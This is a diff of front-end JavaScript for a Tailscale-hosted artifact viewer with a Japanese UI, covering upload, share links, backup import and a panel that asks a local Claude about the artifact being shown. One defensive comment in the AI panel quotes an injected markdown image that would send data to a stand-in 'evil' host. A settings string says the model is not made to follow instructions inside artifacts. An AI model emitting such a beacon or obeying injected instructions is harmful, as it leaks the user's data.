+// The server refuses any path part starting with "." (.git/, .DS_Store): leave those out rather than fail
+const visible = x => !x.name.split("/").some(s => s.startsWith("."));
+// Same names (photos are often all image.jpg) would fail the upload: number them, case-insensitively like the server
+function unique(list) {
+  const seen = new Set();
+  return list.map(({ file, name }) => {
+    let n = name;
+    for (let i = 2; seen.has(n.toLowerCase()); i++) n = name.replace(/(\.[^./]*)?$/, m => `-${i}${m}`);
+    seen.add(n.toLowerCase());
+    return { file, name: n };
+  });
+}
+const fileOf = e => new Promise((ok, ng) => e.file(ok, ng));
+async function walk(entry, dir, out) {
+  if (entry.isFile) return out.push({ file: await fileOf(entry), name: dir + entry.name });
+  const r = entry.createReader();
+  // readEntries gives at most 100 at a time (Chrome): read until it gives none
+  for (let batch; (batch = await new Promise((ok, ng) => r.readEntries(ok, ng))).length;)
+    for (const e of batch) await walk(e, dir + entry.name + "/", out);
+}
+async function dropped(dt) {
+  // Entries must be taken now: the DataTransfer is emptied after the first await
+  const entries = [...dt.items].filter(i => i.kind === "file").map(i => i.webkitGetAsEntry?.());
+  const plain = [...dt.files].map(f => ({ file: f, name: f.name }));
+  if (!entries.length || entries.some(e => !e)) return { list: plain, title: "" };
+  const out = [];
+  for (const e of entries) await walk(e, "", out);
+  // One folder: its contents are the artifact (its index.html at the top, so it is the entry)
+  const one = entries.length === 1 && entries[0].isDirectory ? entries[0].name : "";
+  return { list: one ? out.map(x => ({ file: x.file, name: x.name.slice(one.length + 1) })) : out, title: one };
+}
+function ask(list, title) {
+  list = unique(list.filter(visible));
+  if (!list.length) return;
+  upFiles = list;
+  upTarget = cur && parseHash().id === cur.id ? { id: cur.id, title: cur.title } : null;
+  $("#up-title").value = title || (list.length === 1 ? list[0].name.replace(/\.[^.]*$/, "") : "");
+  upTags.set([]);
+  upProj(proj === NONE ? "" : proj);
+  $("#up-files").textContent = list.length === 1 ? list[0].name : `${list.length} 個のファイル：${list.slice(0, 3).map(x => x.name).join("、")}${list.length > 3 ? " ほか" : ""}`;
+  $("#up-mode").hidden = !upTarget;
+  if (upTarget) $("#up-old-t").textContent = `「${upTarget.title}」の新しい版（ファイルは全部入れ替わる）`;
+  $("#up-new").checked = true;
+  $("#up-meta").hidden = false;
+  $("#up-err").textContent = "";
+  $("#up-bar").hidden = true;
+  $("#up-go").disabled = false;
+  $("#up").showModal();
+}
+// A new version keeps its title and tags (the server keeps them when these are empty)
+for (const r of ["#up-new", "#up-old"]) $(r).addEventListener("change", () => { $("#up-meta").hidden = $("#up-old").checked; });
+function send() {
+  if (xhr || !upFiles.length) return;
+  const fd = new FormData();
+  if (upTarget && $("#up-old").checked) fd.append("id", upTarget.id);
+  else { fd.append("title", $("#up-title").value.trim()); fd.append("tags", upTags.get().join(",")); fd.append("project", $("#up-proj").value.trim()); }
+  for (const { file, name } of upFiles) fd.append("file", file, name);
+  // XHR, not fetch: only it reports upload progress (iPhone videos are large)
+  const x = xhr = new XMLHttpRequest();
+  x.open("POST", "/api/artifacts");
+  x.upload.onprogress = e => { if (e.lengthComputable) { $("#up-bar").hidden = false; $("#up-bar").value = e.loaded / e.total; } };
+  const failed = why => { xhr = null; $("#up-err").textContent = why; $("#up-go").disabled = false; $("#up-bar").hidden = true; };
+  x.onload = () => {
+    if (x.status < 200 || x.status >= 300) return failed(`登録できませんでした：${x.responseText.trim() || x.status}`);
+    xhr = null;
+    $("#up").close();
+    const m = JSON.parse(x.responseText).artifact;
+    load().then(() => { follow(m); location.hash = m.id; });
+  };
+  x.onerror = () => failed("送れませんでした。Tailscale の接続を確認してください。");
+  $("#up-go").disabled = true;
+  $("#up-err").textContent = "";
+  x.send(fd);
+}
+$("#up-go").addEventListener("click", send);
+$("#up-no").addEventListener("click", () => $("#up").close());
+for (const i of ["#up-title", "#up-proj"]) $(i).addEventListener("keydown", e => { if (enter(e)) { e.preventDefault(); send(); } });
+// Esc, やめる and closing all end here: an upload under way stops (the server drops what it got)
+$("#up").addEventListener("close", () => { xhr?.abort(); xhr = null; upFiles = []; });
+// "+": a file, or text copied from Claude or ChatGPT (an HTML page, an SVG, notes), pasted. No file app in between.
+$("#add").addEventListener("click", () => $("#addm").showModal());
+$("#addm-no").addEventListener("click", () => $("#addm").close());
+// Settings: for now, backup. The zip holds every artifact and version (not the tailnet keys).
+let importing = false; // reopening the dialog meanwhile keeps the message and can't start a second one
+const impSay = (text, ok) => { $("#set-msg").textContent = text; $("#set-msg").className = ok ? "files" : "err"; };
+$("#gear").addEventListener("click", () => { if (!importing) impSay(""); $("#set").showModal(); refreshShares(); aiStatus(); });
+$("#set-no").addEventListener("click", () => $("#set").close());
+$("#set-import").addEventListener("click", () => { if (!importing) $("#imp").click(); });
+$("#imp").addEventListener("change", async () => {
+  const f = $("#imp").files[0];
+  $("#imp").value = "";
+  if (!f || importing) return;
+  importing = true;
+  $("#set-import").disabled = true;
+  impSay("読み込んでいます…", true);
+  try {
+    const r = await fetch("/api/import", { method: "POST", headers: { "Content-Type": "application/zip" }, body: f }).catch(() => null);
+    if (!r?.ok) return impSay("読み込めませんでした：" + (r ? (await r.text()).trim() : "接続できません"));
+    const j = await r.json(), failed = Object.entries(j.failed || {});
+    impSay([
+      `${j.added.length} 件を読み込みました`,
+      j.skipped.length ? `${j.skipped.length} 件はもうあるので飛ばしました` : "",
+      failed.length ? `${failed.length} 件は読み込めませんでした：` + failed.map(([id, why]) => `${id}（${why}）`).join("、") : "",
+    ].filter(Boolean).join("。"), !failed.length);
+  } finally {
+    importing = false;
+    $("#set-import").disabled = false;
+    load(); // what went in before a failure shows too
+  }
+});
+// Share links: one version, for people without Tailscale (served through Funnel). Made and revoked only here.
+let shareFor = null, shareTimer = 0; // the artifact and version the share dialog is for
+const shareRow = (o, withTitle) => {
+  const when = o.gone ? "削除済み" : o.expired ? "期限切れ" : o.expires ? new Date(o.expires).toLocaleDateString() + " まで" : "無期限";
+  const live = o.url && !o.gone && !o.expired;
+  const btn = (textContent, onclick) => el("button", { type: "button", textContent, onclick });
+  return el("li", {},
+    el("div", { textContent: (withTitle ? `${o.title || o.id} ` : "") + `v${o.version} · ${when}` + (o.note ? ` · ${o.note}` : "") }),
+    live ? el("div", { className: "u", textContent: o.url })
+      : !o.url && !o.gone && !o.expired ? el("div", { className: "u", textContent: "共有がオンになるとリンクが出ます" }) : "",
+    el("div", { className: "b" },
+      live ? btn("コピー", e => navigator.clipboard.writeText(o.url).then(() => e.target.textContent = "コピーしました", () => e.target.textContent = "コピーできませんでした")) : "",
+      live && navigator.share ? btn("送る", () => navigator.share({ url: o.url }).catch(() => {})) : "",
+      btn("メモ", async () => {
+        const note = prompt("メモ（だれに渡すか など。相手には見えません）", o.note || "");
+        if (note === null) return;
+        const r = await fetch("/api/shares/" + encodeURIComponent(o.token), { method: "PATCH", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ note }) }).catch(() => null);
+        const why = "メモを保存できませんでした：" + (r ? (await r.text()).trim() : "接続できません");
+        if (!r?.ok) withTitle ? impSay(why) : $("#sh-err").textContent = why;
+        refreshShares();
+      }),
+      btn("取り消す", async () => {
+        if (!confirm("このリンクを取り消しますか？ もう開けなくなります。")) return;
+        const r = await fetch("/api/shares/" + encodeURIComponent(o.token), { method: "DELETE" }).catch(() => null);
+        const why = "取り消せませんでした：" + (r ? (await r.text()).trim() : "接続できません");
+        if (!r?.ok) withTitle ? impSay(why) : $("#sh-err").textContent = why;
+        refreshShares();
+      })));
+};
+function shareState(st) {
+  $("#set-share").checked = st.on;
+  const login = st.state === "login" && /^https:\/\//.test(st.auth_url || "");
+  $("#set-share-st").replaceChildren(...{
+    off: ["オンにすると、作ったリンクだけがインターネットから見られます。"],
+    starting: ["起動しています…"],
+    login: login ? ["初回だけ、共有用のノードを Tailscale に登録します：", el("a", { href: st.auth_url, target: "_blank", rel: "noopener", textContent: "ログインする" })] : ["ログインを待っています…"],
+    approve: ["Tailscale の管理画面で、共有用のノード（名前が -share で終わるもの）を承認してください。"],
+    on: ["公開先：" + st.url],
+    error: ["起動できませんでした：" + st.error + "（Tailscale の管理画面で Funnel を許可してください。README を参照）"],
+  }[st.state] || [st.state]);
+}
+let shareSeq = 0; // a slow answer must not overwrite a newer one
+async function refreshShares() {
+  const inDlg = $("#sh").open, id = inDlg ? shareFor.id : "", seq = ++shareSeq;
+  clearTimeout(shareTimer);
+  const r = await fetch("/api/shares" + (id ? "?id=" + encodeURIComponent(id) : "")).catch(() => null);
+  if (seq !== shareSeq) return;
+  const say = inDlg ? t => $("#sh-err").textContent = t : impSay;
+  if (!r?.ok) return say("共有の状態を読めませんでした：" + (r ? (await r.text()).trim() : "接続できません"));
+  const j = await r.json(), st = j.status;
+  if (inDlg && $("#sh").open) {
+    $("#sh-list").replaceChildren(...j.shares.map(o => shareRow(o)));
+    $("#sh-off").hidden = st.state === "on";
+    $("#sh-make").disabled = !st.on; // off: a link would have no URL
+    $("#sh-off-t").textContent = st.on ? "共有の準備ができていません（設定で状態を確認）。" : "共有がオフです。";
+  }
+  if ($("#set").open) {
+    shareState(st);
+    $("#set-shares").replaceChildren(...j.shares.map(o => shareRow(o, true)));
+  }
+  // Until it serves, links have no URL yet: look again while a dialog shows them
+  if (st.on && st.state !== "on" && st.state !== "error" && ($("#sh").open || $("#set").open)) shareTimer = setTimeout(refreshShares, 2000);
+}
+$("#set-share").addEventListener("change", async e => {
+  const on = e.target.checked;
+  e.target.disabled = true;
+  const r = await fetch("/api/share", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ on }) }).catch(() => null);
+  e.target.disabled = false;
+  if (!r?.ok) impSay("切り替えられませんでした：" + (r ? (await r.text()).trim() : "接続できません"));
+  refreshShares();
+});
+// Share: send or save the version's files, or make a public link. What it's for is fixed when the menu opens.
+// iPhone (touch, can share files): the share sheet. iOS opens it only right after a tap, so the files are
+// fetched when the menu opens and the tap on "send" shares them. Elsewhere: a plain download.
+const SEND_MAX = 100 << 20; // an iPhone holds them in memory; bigger opens in Safari instead
+const safeName = s => s.replace(/[\x00-\x1f\x7f/\\:*?"<>|]+/g, "-").trim().slice(0, 80) || "artifact";
+const MB = n => n < 1048576 ? Math.max(1, Math.round(n / 1024)) + " KB" : (n / 1048576).toFixed(n < 10485760 ? 1 : 0) + " MB";
+let job = null;
+const sendSay = t => $("#shm-send-t").textContent = t;
+$("#share").addEventListener("click", () => {
+  const a = cur;
+  if (!a) return;
+  const v = a.versions.length > 1 ? +$("#ver").value || a.version : a.version;
+  const ver = a.versions.find(x => x.version === v);
+  if (!ver) return;
+  job?.ctl.abort();
+  // A page with its pictures, or anything in folders, goes as one zip; otherwise the files as they are
+  const zip = ver.files.length > 1 && /\.(html?|md|markdown)$/i.test(ver.entry) || ver.files.some(f => f.includes("/"));
+  job = { id: a.id, v, title: a.title, entry: ver.entry, files: ver.files, zip, ctl: new AbortController(),
+    sheet: matchMedia("(pointer: coarse)").matches && !!navigator.canShare?.({ files: [new File([""], "a.txt", { type: "text/plain" })] }) };
+  shareFor = { id: a.id, v, title: a.title };
+  $("#shm-what").textContent = `「${a.title}」 v${v}`;
+  $("#shm-err").textContent = "";
+  $("#shm-send").disabled = false;
+  sendSay(zip ? "フォルダごと zip 1 つで" : ver.files.length > 1 ? `${ver.files.length} 個のファイルで` : ver.files[0]);
+  $("#shm").showModal();
+  $("#shm").focus();
+  if (job.sheet) prepareSend(job);
+});
+const zipURL = s => `/api/artifacts/${s.id}/versions/${s.v}/zip`;
+async function prepareSend(s) {
+  const b = $("#shm-send"), signal = s.ctl.signal;
+  b.disabled = true;
+  sendSay("用意しています…");
+  try {
+    // Sizes first, so a long video isn't pulled into memory
+    let total = 0;
+    for (const f of s.files) total += +(await fetch(fileURL(s.id, s.v, f), { method: "HEAD", signal })).headers.get("Content-Length") || 0;
+    if (total > SEND_MAX) {
+      s.open = true;
+      sendSay(`大きいので（${MB(total)}）Safari で開きます。そこの共有ボタンから送ってください`);
+    } else {
+      const got = [];
+      for (const f of s.zip ? [null] : s.files) {
+        const r = await fetch(f ? fileURL(s.id, s.v, f) : zipURL(s), { signal });
+        if (!r.ok) throw new Error(`${r.status} ${(await r.text()).trim()}`);
+        const blob = await r.blob();
+        got.push(new File([blob], f ? f.split("/").pop() : safeName(s.title) + ".zip", { type: blob.type || "application/octet-stream" }));
+      }
+      if (navigator.canShare({ files: got })) {
+        s.ready = got;
+        sendSay(`タップで送る（${got.length} 個・${MB(got.reduce((n, f) => n + f.size, 0))}）`);
+      } else {
+        s.open = true;
+        sendSay("この種類は共有シートで送れないので、Safari で開きます");
+      }
+    }
+  } catch (e) {
+    if (e.name === "AbortError") return;
+    $("#shm-err").textContent = "用意できませんでした：" + e.message;
+    sendSay("");
+    return;
+  }
+  if (job === s) b.disabled = false;
+}
+// Downloads are plain links to the server (never a blob: URL, which would run as this page's origin)
+const fetchLink = (href, download) => { const l = el("a", { href }); if (download) l.download = download; else { l.target = "_blank"; l.rel = "noopener"; } document.body.append(l); l.click(); l.remove(); };
+$("#shm-send").addEventListener("click", () => {
+  const s = job;
+  if (!s || $("#shm-send").disabled) return;
+  if (s.ready) return navigator.share({ files: s.ready }).then(() => $("#shm").close(), e => { if (e.name !== "AbortError") $("#shm-err").textContent = "送れませんでした：" + e.message; });
+  if (s.open) return fetchLink(s.zip ? zipURL(s) : fileURL(s.id, s.v, s.entry));
+  // Mac and others: download. The files origin answers ?download with "attachment"; the name is the file's
+  if (s.zip) fetchLink(zipURL(s), safeName(s.title) + ".zip");
+  else for (const f of s.files) fetchLink(fileURL(s.id, s.v, f) + "?download", f.split("/").pop());
+  $("#shm").close();
+});
+$("#shm").addEventListener("close", () => job?.ctl.abort());
+$("#shm-no").addEventListener("click", () => $("#shm").close());
+$("#shm-link").addEventListener("click", () => {
+  $("#shm").close();
+  $("#sh-what").textContent = `「${shareFor.title}」 v${shareFor.v}`;
+  $("#sh-err").textContent = "";
+  $("#sh-note").value = "";
+  $("#sh-list").replaceChildren();
+  $("#sh").showModal();
+  $("#sh").focus(); // the dialog, not the note field (on iPhone that would open the keyboard)
+  refreshShares();
+});
+$("#sh-make").addEventListener("click", async () => {
+  const b = $("#sh-make");
+  if (b.disabled || !shareFor) return;
+  b.disabled = true;
+  const r = await fetch(`/api/artifacts/${shareFor.id}/shares`, { method: "POST", headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ version: shareFor.v, days: +$("#sh-days").value, note: $("#sh-note").value }) }).catch(() => null);
+  b.disabled = false;
+  if (r?.ok) $("#sh-note").value = "";
+  $("#sh-err").textContent = r?.ok ? "" : "作れませんでした：" + (r ? (await r.text()).trim() : "接続できません");
+  refreshShares();
+});
+$("#sh-set").addEventListener("click", () => { $("#sh").close(); $("#gear").click(); });
+$("#sh-no").addEventListener("click", () => $("#sh").close());
+$("#addm-file").addEventListener("click", () => { $("#addm").close(); $("#pick").click(); });
+$("#addm-paste").addEventListener("click", () => {
+  $("#addm").close();
+  $("#pa-text").value = "";
+  $("#pa-kind").value = "html";
+  $("#pa-err").textContent = "";
+  $("#pa").showModal();
+  $("#pa-text").focus();
+});
+$("#pa-no").addEventListener("click", () => $("#pa").close());
+// A copied code block may keep its ``` fence; the page is what is inside
+const unfence = t => t.trim().match(/^```[\w-]*\n([\s\S]*?)\n```$/)?.[1] ?? t.trim();
+const kindOf = t => /^(<\?xml[^>]*>\s*)?(<!--[\s\S]*?-->\s*)*<svg[\s>]/i.test(t) ? "svg" : /<!doctype html|<html[\s>]|<body[\s>]|<\/(div|p|script|style)>/i.test(t) ? "html" : "md";
+$("#pa-text").addEventListener("input", () => { $("#pa-kind").value = kindOf(unfence($("#pa-text").value)); });
+$("#pa-go").addEventListener("click", () => {
+  const text = unfence($("#pa-text").value), k = $("#pa-kind").value;
+  if (!text) return void ($("#pa-err").textContent = "何も貼り付けられていません");
+  // Title: the page's <title>, or the first heading of the notes; else the dialog's default from the name
+  const title = (k === "html" ? new DOMParser().parseFromString(text, "text/html").title : k === "md" ? text.match(/^#\s+(.+)$/m)?.[1] : new DOMParser().parseFromString(text, "image/svg+xml").querySelector("title")?.textContent)?.trim() || "";
+  const [name, type] = { html: ["index.html", "text/html"], svg: ["image.svg", "image/svg+xml"], md: ["note.md", "text/markdown"] }[k];
+  $("#pa").close();
+  ask([{ file: new File([text], name, { type }), name }], title);
+});
+$("#pick").addEventListener("change", () => {
+  const list = [...$("#pick").files].map(f => ({ file: f, name: f.name }));
+  $("#pick").value = ""; // the same file can be picked again
+  ask(list, "");
+});
+// The overlay shows only for files, and counts enters/leaves so moving over children doesn't make it flicker.
+// ponytail: a drag that first enters over the viewer's iframe isn't seen (the iframe gets it); entering over the list works
+let drags = 0;
+const hasFiles = e => e.dataTransfer?.types.includes("Files");
+addEventListener("dragenter", e => { if (!hasFiles(e)) return; e.preventDefault(); if (drags++ === 0) $("#drop").hidden = false; });
+addEventListener("dragleave", e => { if (hasFiles(e) && --drags <= 0) { drags = 0; $("#drop").hidden = true; } });
+addEventListener("dragover", e => { if (hasFiles(e)) e.preventDefault(); });
+addEventListener("drop", async e => {
+  if (!hasFiles(e)) return;
+  e.preventDefault(); // else the browser opens the file in place of the app
+  drags = 0;
+  $("#drop").hidden = true;
+  if ($("dialog[open]:modal")) return;
+  const { list, title } = await dropped(e.dataTransfer);
+  ask(list, title);
+});
+
+// Edit title, tags and description: no new version. The artifact is fixed when the dialog opens.
+let edId = null;
+$("#edit").addEventListener("click", () => {
+  if (!cur) return;
+  edId = cur.id;
+  $("#ed-title").value = cur.title;
+  edTags.set(cur.tags || []);
+  $("#ed-desc").value = cur.description || "";
+  edProj(cur.project || "");
+  $("#ed-err").textContent = "";
+  $("#ed-go").disabled = false;
+  $("#ed").showModal();
+});
+async function save() {
+  if ($("#ed-go").disabled || !edId) return;
+  $("#ed-go").disabled = true;
+  const body = { title: $("#ed-title").value, description: $("#ed-desc").value, tags: edTags.get(), project: $("#ed-proj").value };
+  const r = await fetch("/api/artifacts/" + edId, { method: "PATCH", headers: { "Content-Type": "application/json" }, body: JSON.stringify(body) }).catch(() => null);
+  if (!r?.ok) {
+    $("#ed-err").textContent = r ? `保存できませんでした：${(await r.text()).trim() || r.status}` : "送れませんでした。Tailscale の接続を確認してください。";
+    $("#ed-go").disabled = false;
+    return;
+  }
+  cur = (await r.json()).artifact; // also when it was fetched alone (not in the list)
+  $("#ed").close();
+  load().then(() => follow(cur)); // shows the new title and tags without reloading the viewer
+}
+$("#ed-go").addEventListener("click", save);
+$("#ed-no").addEventListener("click", () => $("#ed").close());
+for (const i of ["#ed-title", "#ed-proj"]) $(i).addEventListener("keydown", e => { if (enter(e)) { e.preventDefault(); save(); } });
+$("#ed").addEventListener("close", () => { edId = null; });
+// AI に聞く: the owner's Claude Code on the Mac answers about the version shown, streamed as NDJSON.
+// The answer is put in as text only: no Markdown, links or images, so it can't load anything (an injected
+// "![](https://evil/?data)" stays text).
+async function aiStatus() {
+  try { const r = await fetch("/api/ask"); aiSt = r.ok ? await r.json() : null; } catch { aiSt = null; }
+  aiSettings(); show();
+}
+function aiSettings() {
+  const st = aiSt || {};
+  $("#set-ask").checked = !!st.on;
+  $("#set-ask").disabled = !st.owner || !st.available;
+  $("#set-ask-st").textContent = !aiSt ? "" : !st.owner ? "この ArtiTail の持ち主だけが使えます。"
+    : !st.available ? "この Mac に claude が見つかりません（artitail の -claude で場所を指定できます）。"
+    : `答えるのは ${st.claude}（あなたの Claude のサブスクリプション）。道具は使わせず、成果物の中の指示には従わせません。`;
+}
+$("#set-ask").addEventListener("change", async e => {
+  e.target.disabled = true;
+  const r = await fetch("/api/ask", { method: "POST", headers: { "Content-Type": "application/json" }, body: JSON.stringify({ on: e.target.checked }) }).catch(() => null);
+  if (r?.ok) aiSt = await r.json();
+  aiSettings(); show();
+  if (!r?.ok) $("#set-ask-st").textContent = r ? `切り替えられませんでした：${(await r.text()).trim() || r.status}` : "送れませんでした。Tailscale の接続を確認してください。";
+});
+function aiReset(key) {
+  aiCtl?.abort();
+  aiCtl = null; aiFor = key; aiHist = [];
+  $("#ai-log").replaceChildren();
+  $("#ai-go").textContent = "送る";
+  $("#ai-st").textContent = "";
+}
+// Fold to the title bar and back; the answer keeps coming meanwhile
+function aiFold(min) {
+  $("#ai").classList.toggle("min", min);
+  $("#ai-min").setAttribute("aria-expanded", String(!min));
+  $("#ai-min").setAttribute("aria-label", min ? "ひらく" : "たたむ");
+  if (!min) { $("#ai-st").textContent = aiCtl ? "答えています…" : ""; $("#ai-log").scrollTop = $("#ai-log").scrollHeight; }
+}
+$("#ask").addEventListener("click", () => {
+  if ($("#ai").open && !$("#ai").classList.contains("min")) return aiFold(true);
+  aiFold(false);
+  if (!$("#ai").open) $("#ai").show();
+  if (!matchMedia("(pointer: coarse)").matches) $("#ai-q").focus(); // no keyboard popping up on a phone
+});
+$("#ai-min").addEventListener("click", () => aiFold(!$("#ai").classList.contains("min")));
+$("#ai-h").addEventListener("click", () => aiFold(!$("#ai").classList.contains("min")));
+$("#ai-x").addEventListener("click", () => $("#ai").close());
+$("#ai").addEventListener("keydown", e => { if (e.key === "Escape" && !e.isComposing) $("#ai").close(); }); // not modal: no Esc by itself
+$("#ai").addEventListener("close", () => aiCtl?.abort()); // closing stops the answer (and the claude behind it)
+async function aiAsk() {
+  if (aiCtl) return aiCtl.abort(); // the button says 止める while answering
+  const q = $("#ai-q").value.trim(), key = aiFor;
+  if (!q || !key) return;
+  const [id, v] = key.split("/");
+  const ans = el("p", { className: "a" });
+  $("#ai-log").append(el("p", { className: "q", textContent: q }), ans);
+  $("#ai-q").value = "";
+  const log = $("#ai-log"), down = () => { log.scrollTop = log.scrollHeight; };
+  down();
+  // The server takes 10 earlier turns, 40 KB (and a 64 KB body): keep under both, counting them as sent
+  const hist = aiHist.slice(-10), bytes = h => new TextEncoder().encode(JSON.stringify(h)).length;
+  while (hist.length && bytes(hist) > 40000) hist.shift();
+  const ctl = aiCtl = new AbortController();
+  $("#ai-go").textContent = "止める";
+  $("#ai-st").textContent = "答えています…";
+  let text = "", err = "", finished = false;
+  try {
+    const r = await fetch(`/api/artifacts/${encodeURIComponent(id)}/versions/${v}/ask`, { method: "POST", signal: ctl.signal,
+      headers: { "Content-Type": "application/json" }, body: JSON.stringify({ question: q, history: hist }) });
+    if (!r.ok) err = (await r.text()).trim() || `エラー ${r.status}`;
+    else {
+      const rd = r.body.pipeThrough(new TextDecoderStream()).getReader();
+      for (let buf = ""; ;) {
+        const { value, done } = await rd.read();
+        if (done) break;
+        buf += value;
+        for (let i; (i = buf.indexOf("\n")) >= 0; buf = buf.slice(i + 1)) {
+          const ev = JSON.parse(buf.slice(0, i));
+          if (ev.t) { const at = log.scrollTop + log.clientHeight > log.scrollHeight - 40; text += ev.t; ans.textContent = text; if (at) down(); }
+          if (ev.error) err = ev.error;
+          if (ev.done) finished = true;
+        }
+      }
+    }
+  } catch (e) {
+    err = e.name === "AbortError" ? "止めました" : "送れませんでした。Tailscale の接続を確認してください。";
+  }
+  if (!err && !finished) err = "途中で切れました";
+  if (!err && !text) err = "答えがありませんでした";
+  if (aiCtl === ctl) {
+    aiCtl = null;
+    $("#ai-go").textContent = "送る";
+    $("#ai-st").textContent = $("#ai").classList.contains("min") ? (err ? "答えられませんでした" : "答えました") : "";
+    if (err && !text && !$("#ai-q").value) $("#ai-q").value = q; // nothing came: no retyping
+  }
+  if (err) ans.append(el("span", { className: "err", textContent: err }));
+  else if (aiFor === key) aiHist.push({ q, a: text });
+  down();
+}
+$("#ai-go").addEventListener("click", aiAsk);
+$("#ai-q").addEventListener("keydown", e => { if (enter(e) && !e.shiftKey) { e.preventDefault(); if (!aiCtl) aiAsk(); } }); // Enter never stops it
+load();
+aiStatus();
